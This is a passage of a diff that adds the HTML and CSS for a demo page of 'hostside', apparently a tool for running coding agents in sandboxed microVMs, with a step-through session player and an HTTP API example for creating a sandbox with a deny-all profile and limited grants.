+  .pl-play .ic-play { display: none; } .pl-play[data-mode="play"] .ic-play { display: inline; } .pl-play[data-mode="play"] .ic-pause { display: none; }
+  .page .pl-hint .pl-again { font: 500 13.5px/1 var(--sans); letter-spacing: 0; text-decoration: none; color: var(--ink); padding: 0 12px; height: 36px; display: inline-flex; align-items: center; border-radius: 8px; border: 1px solid var(--rule); }
+  .page .pl-hint .pl-again:hover { background: color-mix(in srgb, var(--ink) 8%, transparent); }
+  /* the control bar: attached under the stage, same width */
+  .player > * { order: 5; }
+  .player > .pl-head { order: 0; } .player > .pl-prog { order: 1; } .player > .pl-stage { order: 3; } .player > .pl-bar { order: 4; } .player > .pl-feats { order: 5; }
+  .pl-bar { margin-top: -9px; padding: 8px 12px; min-height: 52px; gap: 8px 16px; border: 1px solid var(--rule); border-radius: 10px; background: color-mix(in srgb, var(--ink) 5%, var(--paper)); }
+  .pl-bar .pl-keys { margin-left: auto; font-size: 12px; color: var(--muted); }
+  @media (max-width: 860px) { .pl-bar .pl-keys { margin-left: 0; order: 4; flex-basis: 100%; } }
+  /* feature summary */
+  .pl-feats { margin: 10px 0 2px; padding-top: 18px; border-top: 1px solid var(--rule); }
+  .pl-feats > h3 { margin: 0 0 20px; font: 700 22px/1.25 var(--display); letter-spacing: var(--h-ls); color: var(--ink); }
+  .pl-feats-grid { list-style: none; margin: 0; padding: 0; display: grid; grid-template-columns: repeat(3, minmax(0, 1fr)); gap: 22px clamp(24px, 3.6vw, 48px); }
+  .pl-feats-grid li { border-top: 1px solid var(--rule); padding-top: 12px; min-width: 0; }
+  .pl-feats-grid h4 { margin: 0 0 5px; font: 700 16px/1.3 var(--sans); color: var(--ink); }
+  .pl-feats-grid p { margin: 0; font: 400 15.5px/1.5 var(--sans); color: var(--muted); text-wrap: pretty; }
+  .pl-feats-grid code { color: var(--ink); }
+  .pl-how { margin-top: 26px; padding-top: 20px; border-top: 1px solid var(--rule); }
+  .pl-how > h3 { margin: 0; font: 700 20px/1.25 var(--display); letter-spacing: var(--h-ls); color: var(--ink); }
+  .pl-how > .pl-feats-lede { margin: 4px 0 18px; font: 400 16px/1.5 var(--sans); color: var(--muted); }
+  .pl-how > .pl-feats-lede a { color: var(--ink); text-underline-offset: 2px; }
+  .pl-how > .pl-feats-lede a:hover { color: var(--brand); }
+  @media (max-width: 860px) {
+    .pl-feats > h3 { font-size: 20px; }
+    .pl-how > h3 { font-size: 18.5px; }
+    .pl-feats-grid { grid-template-columns: repeat(2, minmax(0, 1fr)); gap: 18px 24px; }
+    .pl-how .pl-feats-grid { grid-template-columns: 1fr; gap: 16px; }
+  }
+  @media (max-width: 360px) { .pl-feats-grid { grid-template-columns: 1fr; } }
+  @media (max-width: 700px) { .page .pl-hint .pl-again { height: 44px; } .pl-hint { flex-wrap: wrap; } .pl-head .pl-play { flex: 1 1 100%; } .pl-head { gap: 8px; } }
+  .pl-poster[hidden] { display: none; }
+  .pl-next:focus-visible { outline: 3px solid var(--brand); outline-offset: 3px; }
+  .pl-poster { border-radius: 10px; }
+  .pl-next { position: absolute !important; z-index: 6; left: 50%; top: 50%; transform: translate(-50%, -50%); cursor: pointer; box-sizing: border-box; padding: 12px 22px; border-radius: 10px; background: #efece4; color: #17181c; font: 600 15px/1.2 var(--sans); box-shadow: 0 8px 28px rgb(0 0 0 / .42); white-space: nowrap; }
+  .pl-next[hidden] { display: none; }
+  .pl-next span { color: var(--brand); margin-left: 6px; }
+  .pl-noscript { margin: 0; color: var(--muted); font-size: 15px; }
+  @media (max-width: 860px) {
+    .pl-stage { display: flex; flex-direction: column; height: auto; row-gap: 12px; }
+    .pl-rule { height: 4px; }
+    .pl-hostcol, .pl-under { display: contents; }
+    .pl-hcap { position: static; order: 2; min-height: 96px; }
+    .pl-host { order: 1; }
+    .pl-file { order: 5; }
+    .pl-rule { order: 3; }
+    .pl-vmbox { order: 4; }
+    .pl-chidle { position: static; transform: none; margin-top: 12px; }
+    .pl-stage[data-shot="agent"] .pl-chidle { display: none; }
+    .pl-stage[data-shot="solo"] .pl-rule, .pl-stage[data-shot="solo"] .pl-vmbox { display: none; }
+    .pl-stage[data-shot="vm"] .pl-vm { display: none; }
+    .pl-rule { transform: none !important; }
+    .pl-file { flex: none; max-height: 0; border-width: 0; transition: max-height .4s var(--ease), opacity .4s var(--ease); }
+    .pl-stage.has-file .pl-file { max-height: 270px; border-width: 1px; }
+    .pl-vm { height: 540px; flex: none; }
+    .pl-vin { font-size: 11.5px; padding: 12px 12px 0; }
+    .pl-cap { padding: 0 14px 14px; }
+    .pl-cap p { font-size: 19px; }
+    .pl-dashes { gap: 2px; }
+    .pl-link { display: none; }
+  }
+  @media (prefers-reduced-motion: reduce) { .pl-cur { animation: none; } .pl-hin .pl-l.new { animation: none; } .pl-card { transform: none !important; transition: none !important; } .pl-hscreen, .pl-outbox, .pl-file, .vl, .pl-link { transition: none; } .pl-vin { transition: none !important; } }
+  html:not(.js) #player > :is(.pl-stage, .pl-prog, .pl-bar, .pl-head .pl-transport) { display: none; }
+  /* Session player and chapter menu */
+  #player { scroll-margin-top: 0; gap: 10px; border-radius: 15px; overflow-anchor: none; }
+  .pl-head { gap: 12px; margin: 0; padding: 0; top: 50px; }
+  .pl-head h2 { font-size: clamp(24px, 2.1vw, 32px); }
+  .pl-head .pl-transport { margin-left: auto; display: flex; gap: 6px; align-items: center; }
+  .page .pl-transport .pl-step { display: grid; place-items: center; border: 1px solid var(--rule); width: 40px; height: 40px; padding: 0; border-radius: 8px; }
+  .pl-step svg { width: 18px; height: 18px; }
+  .page .pl-step:disabled { opacity: .32; cursor: default; }
+  .page .pl-step:hover:not(:disabled) { background: var(--ground); }
+  .page .pl-transport .pl-play { min-width: 98px; height: 40px; padding: 0 12px; border-radius: 8px; }
+  .pl-count { font: 500 13px/1 var(--mono); color: var(--muted); margin-right: 8px; white-space: nowrap; }
+  #player .pl-host .chrome { position: relative; }
+  .pl-cover .pl-play:focus-visible { outline-offset: 4px; }
+  #player .pl-stage .pl-card p { text-wrap: pretty; }
+  #player :is(.pl-cap, .pl-hcap) .pl-card:not(.on) { visibility: hidden; }
+  #player .pl-head { border-radius: 6px; }
+  #player .pl-head .pl-step { flex: none; }
+  #player .pl-host .chrome { flex-shrink: 0; }
+  #player .pl-hscreen { scrollbar-color: #939aab #292d36; }
+  #player .pl-cover h3 { max-width: 100%; }
+  #player .pl-stage .pl-card { overflow-wrap: anywhere; }
+  #player .pl-stage .pl-vm .pl-cl { letter-spacing: .04em; }
+
+  @media (max-width: 530px) {
+    #player .pl-stage[data-shot="solo"] .pl-what, #player .pl-stage[data-shot="solo"] .pl-hdwhat { display:none; }
+    #player .pl-stage[data-shot="solo"] .pl-hscreen { font-size:11px; }
+  }
+  .pl-head .pl-duration { margin-left: auto; color: var(--muted); font: 440 12px/1.4 var(--mono); }
+  #player.is-poster .pl-transport, #player:not(.is-poster) .pl-duration { display: none; }
+  #player.is-poster .pl-bar { visibility: hidden; }
+  .pl-head .pl-duration { min-width: 0; }
+  #player .pl-head { padding-block: 5px; min-height: 50px; }
+  #player .pl-stage.poster { height: auto; display: grid; grid-template-columns: minmax(0, 1fr); grid-template-rows: minmax(0, 1fr); min-height: 0; }
+  .pl-stage.poster > :not(.pl-poster) { display: none; }
+  #player .pl-poster:not([hidden]) {
+    position: relative; cursor: auto; display: grid; grid-template-columns: minmax(0, 1fr); gap: 6%;
+    text-align: left; padding: clamp(28px, 4.3vw, 72px); overflow: hidden; isolation: isolate;
+    background: radial-gradient(ellipse at 0 110%, #273552, transparent 74%), #1c202b; color: #f6f6f2;
+  }
+  .pl-cover { align-self: center; padding: 10px 0; }
+  .pl-cover small { font: 500 12px/1.4 var(--mono); color: #aabddf; letter-spacing: .06em; text-transform: uppercase; }
+  .pl-cover h3 { font: 550 clamp(32px, 3.4vw, 52px)/1.03 var(--display); letter-spacing: -.04em; margin: 16px 0; max-width: 15em; text-wrap: balance; }
+  .pl-cover p { font: 400 clamp(16px, 1.27vw, 19px)/1.48 var(--sans); margin: 0 0 26px; color: #ced4e0; max-width: 39ch; text-wrap: pretty; }
+  .page .pl-cover .pl-play { background: #f8f7f2; color: #191f2c; height: 48px; padding: 0 20px; border-radius: 7px; }
+  .page .pl-cover .pl-play:hover { background: #d4e1ff; }
+  .pl-cover .pl-play .pl-eta { display: none; }
+  .pl-cover-art { position: absolute; z-index: -1; bottom: -6px; left: 0; width: 55%; height: 29%; pointer-events: none; mask-image: linear-gradient(90deg, black 42%, transparent 96%); }
+  #player .pl-cover .pl-play:focus-visible { outline: 2px solid #aabddf; }
+  #player .pl-bar { background: none; border: 0; padding: 0; margin: 0; min-height: 30px; }
+  #player .pl-card { border-radius: 10px; box-shadow: 0 4px 12px #18264a14; }
+  #player .pl-hcap p, #player .pl-cap p { font-size: clamp(16px, 1.32vw, 21px); line-height: 1.35; }
+  #player .pl-hscreen { overflow: auto; scrollbar-width: thin; }
+  #player .pl-stage.side-vm .pl-host, #player .pl-stage.side-host .pl-vscroll { filter: none; }
+  @media (min-width: 861px) {
+    #player { --stage: clamp(412px, calc(100svh - 295px), 535px); }
+    #player .pl-stage:not(.poster), #player .pl-stage.poster { height: var(--stage); }
+    #player .pl-stage[data-shot="solo"] .pl-hscreen { min-height: calc(var(--stage) - 25px); max-height: calc(var(--stage) - 25px); margin-top: 0; padding: 24px 26px; }
+    #player .pl-stage:not([data-shot="solo"]) .pl-hscreen { font-size: clamp(11px, .92vw, 14px); max-height: calc(var(--stage) - 208px); }
+    #player .pl-stage[data-shot="vm"] .pl-hscreen { max-height: calc(var(--stage) - 176px); }
+    #player .pl-stage[data-shot="solo"] .pl-stack { left: 56%; }
+    #player .pl-hscreen { margin-top: 0; }
+    #player .pl-stage[data-shot="solo"] .pl-what { max-width: clamp(8ch, calc(90vw - 52ch), 62ch); }
+    #player .pl-vin { padding-top: 24px; }
+  }
+  @media (max-width: 860px) {
+    #player .pl-head { gap: 6px; justify-content: space-between; }
+    #player .pl-poster:not([hidden]) { grid-template-columns: 1fr; gap: 18px; padding: clamp(18px, 5vw, 36px); }
+    .pl-cover { padding: 0; }
+    .pl-cover h3 { font-size: clamp(27px, 6vw, 40px); margin: 8px 0; }
+    .pl-cover p { margin-bottom: 12px; font-size: 15px; max-width: 52ch; }
+    .pl-cover-art { width: 100%; height: 26%; opacity: .21; mask-image: none; }
+    #player .pl-count { font-size: 12px; margin-right: 3px; }
+    #player .pl-stage:not(.poster), #player .pl-stage.poster { min-height: clamp(360px, 56svh, 515px); }
+    #player .pl-stage:not(.poster) { gap: 10px; }
+    #player .pl-stage .pl-rule, #player .pl-stage[data-pane="vm"] .pl-host,
+    #player .pl-stage[data-pane="vm"] .pl-hcap, #player .pl-stage[data-pane="host"][data-shot="agent"] .pl-vmbox,
+    #player .pl-stage:not(.has-file) .pl-file { display: none; }
+    #player .pl-hcap { min-height: 0; }
+    #player .pl-hcap .pl-card:not(.on) { display: none; }
+    #player .pl-head .pl-play, #player .pl-step { flex: none; }
+    #player .pl-head .pl-play { min-width: 84px; }
+    #player .pl-hscreen { margin-top: 0; max-height: clamp(180px, 34svh, 320px); min-height: 76px; padding: 12px; font-size: 12px; }
+    #player .pl-vm { height: clamp(280px, 38svh, 376px); }
+    #player .pl-vmbox { padding: 10px; }
+    #player .pl-vin { padding: 16px 9px 0; }
+    #player .vk-step { font-size: 14px; gap: 6px; padding-left: 4px; }
+    #player .vk-step em { display: none; }
+    #player .vl.vk-quote { margin-left: 16px; }
+    #player .pl-cap { padding: 0 7px 7px; }
+    #player .pl-card { padding: 9px 11px 10px 14px; }
+    #player .pl-bar { flex-wrap: wrap; }
+    #player .pl-keys { flex: 1 0 100%; }
+    #player .pl-dash { height: 24px; }
+  }
+  @media (max-width: 360px) {
+    #player .pl-poster:not([hidden]) { padding: 12px; gap: 12px; }
+    #player .pl-stage:not(.poster), #player .pl-stage.poster { min-height: 380px; }
+    .pl-cover h3 { font-size: clamp(24px, 7vw, 27px); margin: 6px 0; }
+    .pl-cover p { font-size: 14px; line-height: 1.4; }
+    .page .pl-cover .pl-play { height: 44px; }
+  }
+  @media (max-width: 540px) {
+    .pl-head .pl-duration { font-size: 11px; }
+    .pl-head .pl-transport { width: 100%; }
+    .pl-count { flex: 1; }
+    #player .pl-chhead { letter-spacing: .04em; }
+  }
+  /* The API examples and the recorded session share the player heading. */
+  .pl-views { display: flex; gap: 2px; background: var(--ground); border-radius: 8px; padding: 3px; }
+  .pl-views[hidden] { display: none; }
+  .pl-views button { background: transparent; border: 0; border-radius: 6px; font-size: 14px; padding: 8px 12px; }
+  .pl-views button:hover:not([aria-pressed="true"]) { color: var(--brand); }
+  #player.api-view > :is(.pl-stage, .pl-prog, .pl-bar, .pl-text),
+  #player.api-view .pl-head > :is(.pl-transport, .pl-duration) { display: none; }
+  #api { order: 3; scroll-margin-top: 122px; min-width: 0; }
+  #api h3 { margin: 10px 0 4px; font-size: clamp(21px, 2vw, 28px); letter-spacing: var(--h-ls); }
+  #api p { margin: 0; font-size: 16px; line-height: 1.45; color: var(--muted); text-wrap: pretty; }
+  #api code { overflow-wrap: anywhere; color: var(--ink); }
+  #api a, .intro .why a { text-underline-offset: 3px; }
+  .api-actions { display: grid; grid-template-columns: repeat(6, minmax(0, 1fr)); gap: 5px; margin: 22px 0 16px; }
+  .api-actions button { padding: 10px 3px; border: 0; border-bottom: 3px solid var(--rule); border-radius: 0; }
+  .api-actions button:hover, .api-actions button[aria-pressed="true"] { color: var(--brand); border-color: currentColor; background: var(--paper); }
+  .api-actions:empty { display: none; }
+  .api-pair { display: grid; grid-template-columns: repeat(2, minmax(0, 1fr)); margin: 16px 0; gap: 12px; }
+  .api-pair pre, .api-curl pre { margin: 0; padding: clamp(12px, 1.5vw, 22px); background: var(--ground); color: var(--ink); border-radius: 10px; font: 450 clamp(13px, 1.1vw, 16px)/1.55 var(--mono); white-space: pre-wrap; overflow-wrap: anywhere; }
+  .api-pair pre:first-child, .api-curl pre { background: #202530; color: #f4f3ee; }
+  .api-curl { margin: 16px 0; font-size: 15px; }
+  .api-curl summary { cursor: pointer; font-weight: 650; }
+  .api-curl pre { margin-top: 10px; }
+  .api-pair pre:last-child { --t-str: var(--ink); --t-var: var(--ink); --t-num: var(--ask); }
+  .api-pair b { color: var(--ask); display: inline-block; max-width: 100%; margin-bottom: 8px; font-weight: 650; }
+  .api-pair pre:first-child b { color: #a7c5ff; }
+  .api-pair strong { background: color-mix(in srgb, currentColor 14%, transparent); border-radius: 3px; }
+  /* The buttons show the names; a screen reader still finds each example by its heading. */
+  #api .api-h { position: absolute; width: 1px; height: 1px; margin: 0; overflow: hidden; clip-path: inset(50%); white-space: nowrap; }
+  .api-time:not([hidden]) { display: block; margin-top: 12px; font-size: 15px; }
+  .api-time select { margin-left: 4px; font: inherit; border: 1px solid var(--rule); border-radius: 5px; background: var(--paper); color: var(--ink); padding: 5px; }
+  #api .api-links { display: flex; gap: 8px 24px; flex-wrap: wrap; color: var(--ink); font-size: 15px; }
+  @media (max-width: 860px) {
+    .api-actions { grid-template-columns: repeat(3, minmax(0, 1fr)); margin-top: 12px; }
+    .api-actions button { font-size: 13px; }
+    .api-pair { grid-template-columns: minmax(0, 1fr); gap: 8px; }
+    #api p { font-size: 15px; }
+    #player .pl-views button { font-size: 13px; padding: 8px; }
+  }
+  @media (max-width: 700px) {
+    #player .pl-head .pl-duration { display: none; }
+    #player .pl-head .pl-transport { flex-basis: 100%; }
+    #player .pl-count { margin-right: auto; }
+    #player .pl-views { margin-left: auto; }
+    #player .pl-cover .pl-play .pl-eta:not([hidden]) { display: inline; color: inherit; font: 400 12px/1.2 var(--sans); letter-spacing: normal; text-transform: none; }
+    #player .pl-cover .pl-play { font-size: 15px; white-space: nowrap; gap: 6px; padding-inline: 12px; }
+  }
+  @media (max-width: 380px) {
+    #player .pl-head h2 { font-size: 19px; }
+    #player .pl-views button { padding-inline: 5px; }
+    #player .pl-cover .pl-play .pl-eta:not([hidden]) { display: none; }
+  }
+</style>
+</head>
+<body>
+
+<div class="page" id="top">
+<svg width="0" height="0" style="position:absolute" aria-hidden="true" focusable="false"><defs>
+  <symbol id="m-fan-b" viewBox="0 0 1400 1000"><polygon points="0,120 1120,250 0,560" opacity=".036"/><polygon points="0,300 1200,510 0,770" opacity=".032"/><polygon points="0,460 900,740 0,920" opacity=".028"/></symbol>
+  <symbol id="m-fan-a" viewBox="0 0 1400 1000"><polygon points="0,80 640,165 0,410" opacity=".062"/><polygon points="0,175 880,320 0,555" opacity=".056"/><polygon points="0,280 990,500 0,700" opacity=".062"/><polygon points="0,400 845,680 0,840" opacity=".054"/><polygon points="0,535 590,825 0,940" opacity=".048"/></symbol>
+</defs></svg>
+<main>
+<script>document.documentElement.classList.add("js");(function () { var q = new URLSearchParams(location.search), d = document.documentElement; if (q.get("ink") === "mono") d.dataset.ink = "mono"; if (q.get("schematic") === "none") d.setAttribute("data-sch", "none"); if (q.get("shards") === "0") d.setAttribute("data-shards", "0"); })();</script>
+<div class="walled">
+
+  <header class="open">
+    <div class="bg" aria-hidden="true">
+      <svg class="b-shards" viewBox="0 0 1400 1000" preserveAspectRatio="none" fill="currentColor"><polygon points="0,0 1500,0 0,300" opacity=".05"/><polygon points="0,0 1050,0 0,640" opacity=".05" style="--d: .18s"/><polygon points="0,0 620,0 0,1000" opacity=".05" style="--d: .36s"/></svg>
+    </div>
+    <div class="sky">
+    <div class="top">
+      <a class="wm" href="./" aria-label="hostside 0.7.0, alpha"><b>host</b><span class="w" aria-hidden="true"></span><i>side</i><span class="tag" aria-hidden="true"><span class="ver">0.7.0 · </span>alpha</span></a>
+      <nav aria-label="Main"><a href="./#see">See it run</a><a href="./#for">Is it for you</a><a href="./#run">Install</a><a href="./#proven">Status</a><a href="./docs/index.html">Docs</a><a href="https://github.com/storkme/hostside/issues/new/choose">Feedback</a></nav>
+      <a class="out" href="https://github.com/storkme/hostside"><svg class="gh" viewBox="0 0 16 16" aria-hidden="true"><path d="M 8 0 c 4.42 0 8 3.58 8 8 a 8.013 8.013 0 0 1 -5.45 7.59 c -.4 .08 -.55 -.17 -.55 -.38 0 -.27 .01 -1.13 .01 -2.2 0 -.75 -.25 -1.23 -.54 -1.48 1.78 -.2 3.65 -.88 3.65 -3.95 0 -.88 -.31 -1.59 -.82 -2.15 .08 -.2 .36 -1.02 -.08 -2.12 0 0 -.67 -.22 -2.2 .82 -.64 -.18 -1.32 -.27 -2 -.27 -.68 0 -1.36 .09 -2 .27 -1.53 -1.03 -2.2 -.82 -2.2 -.82 -.44 1.1 -.16 1.92 -.08 2.12 -.51 .56 -.82 1.28 -.82 2.15 0 3.06 1.86 3.75 3.64 3.95 -.23 .2 -.44 .55 -.51 1.07 -.46 .21 -1.61 .55 -2.33 -.66 -.15 -.24 -.6 -.83 -1.23 -.82 -.67 .01 -.27 .38 .01 .53 .34 .19 .73 .9 .82 1.13 .16 .45 .68 1.31 2.69 .94 0 .67 .01 1.3 .01 1.49 0 .21 -.15 .45 -.55 .38 A 7.995 7.995 0 0 1 0 8 c 0 -4.42 3.58 -8 8 -8 Z"/></svg>GitHub</a>
+      <button class="motion" type="button" aria-label="Pause homepage animation" title="Pause homepage animation" hidden>
+        <svg width="24" height="24" viewBox="0 0 24 24" fill="currentColor" aria-hidden="true">
+          <circle cx="12" cy="12" r="10" fill="none" stroke="currentColor"/>
+          <path class="pause" d="M8.5 8h2.5v8H8.5zM13 8h2.5v8H13z"/>
+          <path class="play" d="M9.5 7.5 17 12l-7.5 4.5z"/>
+        </svg>
+      </button>
+    </div>
+    <div class="intro-wrap"><div class="intro" id="why" aria-labelledby="h-why">
+      <h1 class="lead" id="h-why">A real session, step by step</h1>
+      <div class="why"><p>Highlights of a recorded session, with every command written out below, and the same steps over the HTTP API. <a href="./">Back to hostside</a>.</p></div>
+    </div></div>
+    </div>
+  </header>
+
+  <div class="story" id="how">
+    <div class="shard r top-r" aria-hidden="true"><svg viewBox="0 0 1400 1000" preserveAspectRatio="none"><use class="sh-b" href="#m-fan-b"/><use class="sh-a" href="#m-fan-a"/></svg></div>
+    <div class="shard l mid-l" aria-hidden="true"><svg viewBox="0 0 1400 1000" preserveAspectRatio="none"><use class="sh-b" href="#m-fan-b"/><use class="sh-a" href="#m-fan-a"/></svg></div>
+    <section class="player linebox is-poster" id="player" aria-labelledby="h-player">
+      <div class="pl-head"><h2 id="h-player">See it run</h2>
+        <div class="pl-views" role="group" aria-label="Demo view" hidden>
+          <button type="button" data-view="session" aria-pressed="true">CLI session</button>
+          <button type="button" data-view="api" aria-pressed="false">HTTP API</button>
+        </div>
+        <span class="pl-duration">step through · about a minute</span>
+        <div class="pl-transport"><span class="pl-count"></span>
+          <button type="button" class="pl-step pl-prev" title="Previous step" aria-label="Previous step"><svg viewBox="0 0 20 20" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linejoin="round" aria-hidden="true"><path d="M4 3v14M16 4l-9 6 9 6Z"/></svg></button>
+          <button type="button" class="pl-play" data-mode="play"><svg viewBox="0 0 16 16" aria-hidden="true"><g class="ic-pause"><rect x="4" y="3" width="2.8" height="10" rx=".8"/><rect x="9.2" y="3" width="2.8" height="10" rx=".8"/></g><path class="ic-play" d="M5 3.2v9.6a.5.5 0 0 0 .77.42l7.4-4.8a.5.5 0 0 0 0-.84l-7.4-4.8A.5.5 0 0 0 5 3.2z"/></svg><span class="pl-playl">Play the session</span><small class="pl-eta">about a minute</small></button>
+          <button type="button" class="pl-step pl-forward" title="Next step" aria-label="Next step"><svg viewBox="0 0 20 20" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linejoin="round" aria-hidden="true"><path d="M16 3v14M4 4l9 6-9 6Z"/></svg></button>
+        </div>
+      </div>
+      <div class="pl-prog" role="group" aria-label="Demo chapters and steps"></div>
+      <div class="pl-stage poster" id="pl-stage" role="group" aria-label="Highlights of a recorded hostside session with shortened commands">
+        <div class="pl-poster"><div class="pl-cover">
+            <small>Session highlights · pi · HS-222</small>
+            <h3>The agent can read the ticket. Can it reply?</h3>
+            <p>We ask our coding agent to pick up a task. It starts with read-only access to the tracker.</p>
+          </div>
+          <svg aria-hidden="true" class="pl-cover-art" viewBox="0 0 700 148" preserveAspectRatio="none" fill="none" stroke-width=".8" stroke-opacity=".53"><path stroke="#85a5ff" d="M-5 8.0 C132 222.0 210 -48.0 390 67 S550 -68.0 700 111.0"/><path stroke="#85a5ff" d="M-5 10.9 C132 210.3 210 -39.4 390 67 S550 -55.1 700 101.7"/><path stroke="#85a5ff" d="M-5 13.7 C132 198.6 210 -30.9 390 67 S550 -42.3 700 92.4"/><path stroke="#85a5ff" d="M-5 16.6 C132 186.9 210 -22.3 390 67 S550 -29.4 700 83.1"/><path stroke="#85a5ff" d="M-5 19.4 C132 175.1 210 -13.7 390 67 S550 -16.6 700 73.9"/><path stroke="#85a5ff" d="M-5 22.3 C132 163.4 210 -5.1 390 67 S550 -3.7 700 64.6"/><path stroke="#85a5ff" d="M-5 25.1 C132 151.7 210 3.4 390 67 S550 9.1 700 55.3"/><path stroke="#85a5ff" d="M-5 28.0 C132 140.0 210 12.0 390 67 S550 22.0 700 46.0"/><path stroke="#85a5ff" d="M-5 30.9 C132 128.3 210 20.6 390 67 S550 34.9 700 36.7"/><path stroke="#85a5ff" d="M-5 33.7 C132 116.6 210 29.1 390 67 S550 47.7 700 27.4"/><path stroke="#85a5ff" d="M-5 36.6 C132 104.9 210 37.7 390 67 S550 60.6 700 18.1"/><path stroke="#85a5ff" d="M-5 39.4 C132 93.1 210 46.3 390 67 S550 73.4 700 8.9"/><path stroke="#85a5ff" d="M-5 42.3 C132 81.4 210 54.9 390 67 S550 86.3 700 -0.4"/><path stroke="#85a5ff" d="M-5 45.1 C132 69.7 210 63.4 390 67 S550 99.1 700 -9.7"/><path stroke="#85a5ff" d="M-5 48.0 C132 58.0 210 72.0 390 67 S550 112.0 700 -19.0"/><path stroke="#76e4d3" d="M-5 34.0 C132 206.0 210 -22.0 390 76 S550 -46.0 700 153.0"/><path stroke="#76e4d3" d="M-5 36.9 C132 194.3 210 -13.4 390 76 S550 -33.1 700 143.7"/><path stroke="#76e4d3" d="M-5 39.7 C132 182.6 210 -4.9 390 76 S550 -20.3 700 134.4"/><path stroke="#76e4d3" d="M-5 42.6 C132 170.9 210 3.7 390 76 S550 -7.4 700 125.1"/><path stroke="#76e4d3" d="M-5 45.4 C132 159.1 210 12.3 390 76 S550 5.4 700 115.9"/><path stroke="#76e4d3" d="M-5 48.3 C132 147.4 210 20.9 390 76 S550 18.3 700 106.6"/><path stroke="#76e4d3" d="M-5 51.1 C132 135.7 210 29.4 390 76 S550 31.1 700 97.3"/><path stroke="#76e4d3" d="M-5 54.0 C132 124.0 210 38.0 390 76 S550 44.0 700 88.0"/><path stroke="#76e4d3" d="M-5 56.9 C132 112.3 210 46.6 390 76 S550 56.9 700 78.7"/><path stroke="#76e4d3" d="M-5 59.7 C132 100.6 210 55.1 390 76 S550 69.7 700 69.4"/><path stroke="#76e4d3" d="M-5 62.6 C132 88.9 210 63.7 390 76 S550 82.6 700 60.1"/><path stroke="#76e4d3" d="M-5 65.4 C132 77.1 210 72.3 390 76 S550 95.4 700 50.9"/><path stroke="#76e4d3" d="M-5 68.3 C132 65.4 210 80.9 390 76 S550 108.3 700 41.6"/><path stroke="#76e4d3" d="M-5 71.1 C132 53.7 210 89.4 390 76 S550 121.1 700 32.3"/><path stroke="#76e4d3" d="M-5 74.0 C132 42.0 210 98.0 390 76 S550 134.0 700 23.0"/><path stroke="#dea1fd" d="M-5 60.0 C132 190.0 210 4.0 390 85 S550 -24.0 700 195.0"/><path stroke="#dea1fd" d="M-5 62.9 C132 178.3 210 12.6 390 85 S550 -11.1 700 185.7"/><path stroke="#dea1fd" d="M-5 65.7 C132 166.6 210 21.1 390 85 S550 1.7 700 176.4"/><path stroke="#dea1fd" d="M-5 68.6 C132 154.9 210 29.7 390 85 S550 14.6 700 167.1"/><path stroke="#dea1fd" d="M-5 71.4 C132 143.1 210 38.3 390 85 S550 27.4 700 157.9"/><path stroke="#dea1fd" d="M-5 74.3 C132 131.4 210 46.9 390 85 S550 40.3 700 148.6"/><path stroke="#dea1fd" d="M-5 77.1 C132 119.7 210 55.4 390 85 S550 53.1 700 139.3"/><path stroke="#dea1fd" d="M-5 80.0 C132 108.0 210 64.0 390 85 S550 66.0 700 130.0"/><path stroke="#dea1fd" d="M-5 82.9 C132 96.3 210 72.6 390 85 S550 78.9 700 120.7"/><path stroke="#dea1fd" d="M-5 85.7 C132 84.6 210 81.1 390 85 S550 91.7 700 111.4"/><path stroke="#dea1fd" d="M-5 88.6 C132 72.9 210 89.7 390 85 S550 104.6 700 102.1"/><path stroke="#dea1fd" d="M-5 91.4 C132 61.1 210 98.3 390 85 S550 117.4 700 92.9"/><path stroke="#dea1fd" d="M-5 94.3 C132 49.4 210 106.9 390 85 S550 130.3 700 83.6"/><path stroke="#dea1fd" d="M-5 97.1 C132 37.7 210 115.4 390 85 S550 143.1 700 74.3"/><path stroke="#dea1fd" d="M-5 100.0 C132 26.0 210 124.0 390 85 S550 156.0 700 65.0"/></svg>
+        </div>
+        <div class="pl-hostcol">
+          <div class="term pl-host" tabindex="0" role="group" aria-label="The host terminal. Space skips a step, left and right arrow keys step, P pauses or resumes.">
+            <div class="chrome"><i></i><i></i><i></i><span class="pl-cl">on the host</span><span class="pl-state" hidden></span></div>
+            <div class="pl-hscreen" aria-hidden="true"></div>
+          </div>
+          <div class="pl-under">
+            <div class="pl-hcap" aria-live="polite"><div class="pl-card"><p></p></div><div class="pl-card"><p></p></div></div>
+            <aside class="term pl-file" aria-label="The file whose lines decide this moment" aria-hidden="true"><div class="pl-fpath"></div><ol class="pl-lines"></ol></aside>
+          </div>
+        </div>
+        <div class="pl-rule" aria-hidden="true"></div>
+        <div class="pl-vmbox" role="group" aria-label="A microVM, with the agent's session inside it">
+          <div class="pl-chhead" aria-hidden="true"><span class="pl-chtitle"></span><span class="pl-chname"></span></div>
+          <div class="pl-chspec" aria-hidden="true"></div>
+          <div class="pl-chidle" aria-hidden="true"><i></i>idle</div>
+        <div class="term vm pl-vm" tabindex="0" role="group" aria-label="Your agent, in the microVM: a summary of its session, with quoted lines.">
+          <div class="chrome"><i></i><i></i><i></i><span class="pl-cl">agent session · summary</span></div>
+          <div class="pl-vscroll" aria-hidden="true"><div class="pl-vin"></div></div>
+          <div class="pl-cap" aria-live="polite"><div class="pl-card"><p></p></div><div class="pl-card"><p></p></div></div>
+        </div>
+        </div>
+        <svg class="pl-link" aria-hidden="true"><path d=""/><circle cx="0" cy="0" r="3.5"/></svg>
+      </div>
+            <div class="pl-bar pl-hint"><div class="pl-ctl"><button type="button" class="pl-again">Restart</button></div><span class="pl-keys"><span class="k-hover">← Back · → Skip · P Play or pause</span><span class="k-touch">Tap to skip a step or choose a dash to jump</span></span></div>
+      <section id="api" aria-labelledby="api-title">
+        <h3 id="api-title">Run a sandbox from your app</h3>
+        <p>Your app sends HTTP over a Unix socket such as <code>/run/hostside/dev/api.sock</code>. Examples show selected response fields.</p>
+        <div class="api-actions" role="group" aria-label="API examples"></div>
+        <div class="api-examples" aria-live="polite">
+          <article>
+            <h4>Create a sandbox</h4>
+            <p>Start from an environment with pi and the project installed. Grant access to the model and read-only access to the tracker.</p>
+            <div class="api-pair">
+              <pre><b>POST /v1/sandboxes</b>
+{
+  "task": "HS-222",
+  "source": {"environment": "hostside"},
+  "timeout_ms": 2400000,
+  "profile": "deny-all",
+  "grants": ["model.openrouter", "tracker.read"]
+}</pre>
+              <pre><b>201 Created</b>
+{
+  "name": "sw-dev-1",
+  "status": "running",
+  "cwd": "/work/sandbox"
